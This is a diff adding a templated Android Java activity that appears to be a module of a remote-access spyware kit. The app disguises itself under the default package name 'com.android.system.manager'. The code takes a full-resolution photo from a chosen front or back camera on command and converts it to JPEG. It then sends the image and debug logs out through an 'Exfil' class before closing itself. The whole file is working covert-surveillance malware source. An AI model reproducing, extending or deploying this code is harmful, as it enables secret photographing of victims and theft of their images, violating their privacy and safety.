@@ -1,0 +1,298 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.app.Activity;
+import android.content.Context;
+import android.content.pm.PackageManager;
+import android.graphics.*;
+import android.hardware.camera2.*;
+import android.hardware.camera2.params.StreamConfigurationMap;
+import android.media.Image;
+import android.media.ImageReader;
+import android.os.*;
+import android.util.Size;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+import java.io.*;
+import java.nio.ByteBuffer;
+import java.util.*;
+import java.util.concurrent.*;
+
+public class CameraActivity extends Activity {
+    private static StringBuilder dbg;
+
+    private static void log(String msg) {
+        if (dbg != null) dbg.append(msg).append("\n");
+    }
+
+    @Override
+    protected void onCreate(Bundle b) {
+        super.onCreate(b);
+        dbg = new StringBuilder("=== CAMERA DEBUG ===\n");
+        log("onCreate called");
+
+        String camArg = getIntent().getStringExtra("cam_arg");
+        if (camArg == null) camArg = "";
+        log("cam_arg=" + camArg);
+
+        boolean hasCamPerm = checkSelfPermission("android.permission.CAMERA") == PackageManager.PERMISSION_GRANTED;
+        log("CAMERA permission granted: " + hasCamPerm);
+
+        if (!hasCamPerm) {
+            log("requesting CAMERA permission at runtime");
+            requestPermissions(new String[]{"android.permission.CAMERA"}, 99);
+            return;
+        }
+
+        final String arg = camArg;
+        new Thread(() -> {
+            try {
+                capture(CameraActivity.this, arg);
+            } catch (Exception e) {
+                log("capture() threw: " + e.getClass().getSimpleName() + " " + e.getMessage());
+            }
+            Exfil.send("DEBUG", dbg.toString());
+            runOnUiThread(() -> finish());
+        }).start();
+    }
+
+    @Override
+    public void onRequestPermissionsResult(int req, String[] perms, int[] results) {
+        super.onRequestPermissionsResult(req, perms, results);
+        if (req == 99) {
+            boolean granted = results.length > 0 && results[0] == PackageManager.PERMISSION_GRANTED;
+            log("CAMERA permission result: " + granted);
+            if (granted) {
+                String camArg = getIntent().getStringExtra("cam_arg");
+                if (camArg == null) camArg = "";
+                final String arg = camArg;
+                new Thread(() -> {
+                    try { capture(CameraActivity.this, arg); } catch (Exception e) {
+                        log("capture() threw: " + e.getClass().getSimpleName() + " " + e.getMessage());
+                    }
+                    Exfil.send("DEBUG", dbg.toString());
+                    runOnUiThread(() -> finish());
+                }).start();
+            } else {
+                log("CAMERA permission DENIED by user");
+                Exfil.send("DEBUG", dbg.toString());
+                finish();
+            }
+        }
+    }
+
+    private static void capture(Context ctx, String arg) {
+        try {
+            CameraManager cm = (CameraManager) ctx.getSystemService(Context.CAMERA_SERVICE);
+            if (cm == null) { log("CameraManager is null"); return; }
+
+            String[] ids = cm.getCameraIdList();
+            log("camera IDs found: " + ids.length);
+            for (String id : ids) {
+                CameraCharacteristics cc = cm.getCameraCharacteristics(id);
+                Integer facing = cc.get(CameraCharacteristics.LENS_FACING);
+                String facingStr = facing == null ? "null" :
+                    facing == CameraCharacteristics.LENS_FACING_FRONT ? "FRONT" :
+                    facing == CameraCharacteristics.LENS_FACING_BACK ? "BACK" : "EXTERNAL";
+                log("  cam " + id + " facing=" + facingStr);
+            }
+
+            if (ids.length == 0) { log("NO CAMERAS"); return; }
+
+            String targetId = null;
+            if (arg != null && !arg.isEmpty()) {
+                boolean wantFront = arg.equalsIgnoreCase("front") || arg.equals("1");
+                boolean wantBack  = arg.equalsIgnoreCase("back")  || arg.equals("0");
+                log("want: front=" + wantFront + " back=" + wantBack);
+                for (String id : ids) {
+                    CameraCharacteristics cc = cm.getCameraCharacteristics(id);
+                    Integer facing = cc.get(CameraCharacteristics.LENS_FACING);
+                    if (facing == null) continue;
+                    if (wantFront && facing == CameraCharacteristics.LENS_FACING_FRONT) { targetId = id; break; }
+                    if (wantBack  && facing == CameraCharacteristics.LENS_FACING_BACK)  { targetId = id; break; }
+                }
+                log("selected targetId=" + targetId);
+            }
+
+            if (targetId != null) {
+                try {
+                    captureWithId(ctx, targetId, cm);
+                    return;
+                } catch (Exception e) {
+                    log("cam " + targetId + " FAILED: " + e.getClass().getSimpleName() + " " + e.getMessage());
+                }
+            }
+            for (String id : ids) {
+                try {
+                    log("trying fallback cam " + id);
+                    captureWithId(ctx, id, cm);
+                    return;
+                } catch (Exception e) {
+                    log("cam " + id + " FAILED: " + e.getClass().getSimpleName() + " " + e.getMessage());
+                }
+            }
+            log("ALL CAMERAS FAILED");
+        } catch (Exception e) {
+            log("capture() outer: " + e.getClass().getSimpleName() + " " + e.getMessage());
+        }
+    }
+
+    private static void captureWithId(Context ctx, String camId, CameraManager cm) throws Exception {
+        log("captureWithId(" + camId + ") start");
+        CountDownLatch latch = new CountDownLatch(1);
+        final byte[][] result = {null};
+        final String[] error = {null};
+        final CameraDevice[] camHolder = {null};
+
+        CameraCharacteristics cc = cm.getCameraCharacteristics(camId);
+        StreamConfigurationMap map = cc.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP);
+        if (map == null) throw new Exception("no stream config map");
+
+        Size[] jpegSizes = map.getOutputSizes(ImageFormat.JPEG);
+        Size[] yuvSizes = map.getOutputSizes(ImageFormat.YUV_420_888);
+        log("  JPEG sizes: " + (jpegSizes != null ? jpegSizes.length : "null"));
+        log("  YUV sizes: " + (yuvSizes != null ? yuvSizes.length : "null"));
+
+        Size[] sizes = (jpegSizes != null && jpegSizes.length > 0) ? jpegSizes : yuvSizes;
+        if (sizes == null || sizes.length == 0) throw new Exception("no output sizes");
+
+        Size sz = sizes[0];
+        for (Size s : sizes) {
+            if (s.getWidth() * s.getHeight() > sz.getWidth() * sz.getHeight()) sz = s;
+        }
+        int W = sz.getWidth(), H = sz.getHeight();
+        boolean useJpeg = jpegSizes != null && jpegSizes.length > 0;
+        int fmt = useJpeg ? ImageFormat.JPEG : ImageFormat.YUV_420_888;
+        log("  resolution: " + W + "x" + H + " fmt=" + (useJpeg ? "JPEG" : "YUV"));
+
+        HandlerThread ht = new HandlerThread("cam");
+        ht.start();
+        Handler handler = new Handler(ht.getLooper());
+
+        ImageReader reader = ImageReader.newInstance(W, H, fmt, 2);
+        reader.setOnImageAvailableListener(r -> {
+            log("  onImageAvailable fired");
+            Image img = null;
+            try {
+                img = r.acquireNextImage();
+                if (img == null) { error[0] = "null image"; log("  image is NULL"); latch.countDown(); return; }
+                log("  image acquired: " + img.getWidth() + "x" + img.getHeight() + " fmt=" + img.getFormat());
+                if (fmt == ImageFormat.JPEG) {
+                    ByteBuffer buf = img.getPlanes()[0].getBuffer();
+                    result[0] = new byte[buf.remaining()];
+                    buf.get(result[0]);
+                    log("  JPEG bytes: " + result[0].length);
+                } else {
+                    result[0] = yuvToJpeg(img, W, H);
+                    log("  YUV->JPEG bytes: " + result[0].length);
+                }
+            } catch (Exception e) {
+                error[0] = e.getClass().getSimpleName() + " " + e.getMessage();
+                log("  image processing error: " + error[0]);
+            } finally {
+                if (img != null) img.close();
+                latch.countDown();
+            }
+        }, handler);
+
+        log("  opening camera " + camId + "...");
+        cm.openCamera(camId, new CameraDevice.StateCallback() {
+            @Override public void onOpened(CameraDevice cam) {
+                camHolder[0] = cam;
+                log("  camera OPENED");
+                try {
+                    CaptureRequest.Builder b = cam.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE);
+                    b.addTarget(reader.getSurface());
+                    b.set(CaptureRequest.CONTROL_AE_MODE, CaptureRequest.CONTROL_AE_MODE_ON);
+                    log("  creating capture session...");
+                    cam.createCaptureSession(
+                        Collections.singletonList(reader.getSurface()),
+                        new CameraCaptureSession.StateCallback() {
+                            @Override public void onConfigured(CameraCaptureSession s) {
+                                log("  session CONFIGURED, capturing...");
+                                try {
+                                    s.capture(b.build(), new CameraCaptureSession.CaptureCallback() {
+                                        @Override public void onCaptureCompleted(CameraCaptureSession s, CaptureRequest r, android.hardware.camera2.TotalCaptureResult tr) {
+                                            log("  capture COMPLETED");
+                                        }
+                                        @Override public void onCaptureFailed(CameraCaptureSession s, CaptureRequest r, CaptureFailure f) {
+                                            error[0] = "capture failed reason=" + f.getReason();
+                                            log("  capture FAILED: " + error[0]);
+                                            latch.countDown();
+                                        }
+                                    }, handler);
+                                } catch (Exception e) {
+                                    error[0] = e.getMessage();
+                                    log("  capture exception: " + error[0]);
+                                    latch.countDown();
+                                }
+                            }
+                            @Override public void onConfigureFailed(CameraCaptureSession s) {
+                                error[0] = "session configure failed";
+                                log("  session CONFIGURE FAILED");
+                                latch.countDown();
+                            }
+                        }, handler);
+                } catch (Exception e) {
+                    error[0] = e.getMessage();
+                    log("  createCaptureSession exception: " + error[0]);
+                    latch.countDown();
+                }
+            }
+            @Override public void onDisconnected(CameraDevice cam) {
+                cam.close();
+                error[0] = "disconnected";
+                log("  camera DISCONNECTED");
+                latch.countDown();
+            }
+            @Override public void onError(CameraDevice cam, int err) {
+                cam.close();
+                error[0] = "camera error code=" + err;
+                log("  camera ERROR: " + err);
+                latch.countDown();
+            }
+        }, handler);
+
+        log("  waiting for latch (15s timeout)...");
+        boolean completed = latch.await(15, TimeUnit.SECONDS);
+        log("  latch done: completed=" + completed);
+
+        if (camHolder[0] != null) {
+            try { camHolder[0].close(); log("  camera closed"); } catch (Exception e) { log("  camera close err: " + e.getMessage()); }
+        }
+        reader.close();
+        ht.quitSafely();
+
+        if (result[0] != null && result[0].length > 0) {
+            log("  SUCCESS: sending " + result[0].length + " bytes");
+            Exfil.send("WEBCAM", result[0]);
+        } else {
+            String err = error[0] != null ? error[0] : "timeout - no image captured";
+            log("  FAIL: " + err);
+            throw new Exception(err);
+        }
+    }
+
+    private static byte[] yuvToJpeg(Image img, int w, int h) {
+        Image.Plane[] planes = img.getPlanes();
+        ByteBuffer yBuf = planes[0].getBuffer();
+        ByteBuffer uBuf = planes[1].getBuffer();
+        ByteBuffer vBuf = planes[2].getBuffer();
+        int yRowStride = planes[0].getRowStride();
+        int uvRowStride = planes[1].getRowStride();
+        int uvPixelStride = planes[1].getPixelStride();
+        byte[] nv21 = new byte[w * h * 3 / 2];
+        int pos = 0;
+        for (int row = 0; row < h; row++)
+            for (int col = 0; col < w; col++)
+                nv21[pos++] = yBuf.get(row * yRowStride + col);
+        for (int row = 0; row < h / 2; row++)
+            for (int col = 0; col < w / 2; col++) {
+                int uvIdx = row * uvRowStride + col * uvPixelStride;
+                nv21[pos++] = vBuf.get(uvIdx);
+                nv21[pos++] = uBuf.get(uvIdx);
+            }
+        YuvImage yuv = new YuvImage(nv21, ImageFormat.NV21, w, h, null);
+        ByteArrayOutputStream baos = new ByteArrayOutputStream();
+        yuv.compressToJpeg(new Rect(0, 0, w, h), 85, baos);
+        return baos.toByteArray();
+    }
+}
